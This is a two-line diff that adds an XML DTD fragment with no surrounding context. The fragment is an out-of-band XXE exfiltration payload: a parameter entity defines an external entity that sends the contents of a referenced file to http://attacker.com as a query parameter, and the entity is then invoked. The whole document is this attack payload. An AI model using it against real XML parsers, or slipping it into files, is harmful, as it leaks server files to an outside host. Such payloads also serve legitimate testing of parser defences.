@@ -1,0 +1,2 @@
+<!ENTITY % payload "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?data=%file;'>">
+%payload;
